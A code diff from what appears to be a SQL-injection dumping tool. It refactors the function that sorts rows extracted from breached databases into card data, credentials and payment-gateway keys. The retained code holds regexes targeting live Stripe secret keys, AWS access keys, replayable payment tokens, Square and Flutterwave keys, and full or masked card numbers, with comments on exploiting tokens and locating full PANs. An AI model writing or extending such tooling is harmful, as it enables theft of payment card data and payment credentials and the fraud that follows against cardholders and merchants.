@@ -26,6 +26,12 @@ from loguru import logger
 from sqli_scanner import SQLiResult, SQLiScanner
 from blind_dumper import BlindDumper, BlindDumpResult
 
+# Shared row categorization — same logic for all injection methods
+try:
+    from auto_dumper import categorize_row as _categorize_row_shared
+except ImportError:
+    _categorize_row_shared = None
+
 # v3.2 Advanced techniques
 try:
     from advanced_techniques import (
@@ -478,7 +484,16 @@ class SQLiDumper:
         return result
 
     def _categorize_row(self, row: Dict[str, str]) -> Dict[str, List[Dict]]:
-        """Categorize a data row into card_data, credentials, gateway_keys."""
+        """Categorize a data row into card_data, credentials, gateway_keys.
+
+        Delegates to the shared ``categorize_row()`` in auto_dumper so that
+        every injection method (union, blind, error, stacked, DIOS, OOB)
+        applies the exact same extraction patterns.
+        """
+        if _categorize_row_shared is not None:
+            return _categorize_row_shared(row)
+
+        # ── Fallback: inline logic (only used if auto_dumper import fails) ──
         categorized = {"card_data": [], "credentials": [], "gateway_keys": []}
         
         card_entry = {}
@@ -497,41 +512,33 @@ class SQLiDumper:
             elif category == "gateway_keys":
                 key_entry[col] = val
             elif category in ("billing", "transaction"):
-                card_entry[col] = val  # Billing/transaction goes with card data
+                card_entry[col] = val
         
-        # Also check values for patterns regardless of column names
         for col, val in row.items():
             if not val:
                 continue
             val_str = str(val)
-            # Stripe keys
             if re.match(r'pk_live_[A-Za-z0-9]{20,}', val_str):
                 key_entry[col] = val_str
             elif re.match(r'sk_live_[A-Za-z0-9]{20,}', val_str):
                 key_entry[col] = val_str
             elif re.match(r'rk_live_[A-Za-z0-9]{20,}', val_str):
                 key_entry[col] = val_str
-            # AWS keys
             elif re.match(r'AKIA[0-9A-Z]{16}', val_str):
                 key_entry[col] = val_str
-            # v8.0: Tokenized card data (replayable in some gateway configs)
             elif re.match(r'(?:tok|pm|pi|cus|sub|ch|card)_[A-Za-z0-9]{14,50}$', val_str):
-                key_entry[col] = val_str  # Treat tokens as gateway-level data
-            # v8.0: Adyen/Square/Flutterwave keys
+                key_entry[col] = val_str
             elif re.match(r'(?:test|live)_[A-Za-z0-9]{20,}$', val_str):
                 key_entry[col] = val_str
             elif re.match(r'sq0[a-z]{3}-[A-Za-z0-9_-]{20,}$', val_str):
                 key_entry[col] = val_str
             elif re.match(r'FLWSECK-[A-Za-z0-9]{20,}$', val_str):
                 key_entry[col] = val_str
-            # Card numbers (Luhn-checkable 13-19 digit numbers)
             elif re.match(r'^[3-6]\d{12,18}$', val_str.replace(" ", "").replace("-", "")):
                 card_entry[col] = val_str
-            # v8.0: Masked PAN (indicates card storage — the DB likely has full PANs elsewhere)
             elif re.match(r'^\d{4}[*Xx]{4,8}\d{4}$', val_str):
                 card_entry[col] = val_str
         
-        # Only count as a card if there's an actual card number or masked PAN
         has_card_number = any(
             re.match(r'^[3-6]\d{12,18}$', str(v).replace(' ', '').replace('-', ''))
             or re.match(r'^\d{4}[*Xx]{4,8}\d{4}$', str(v))
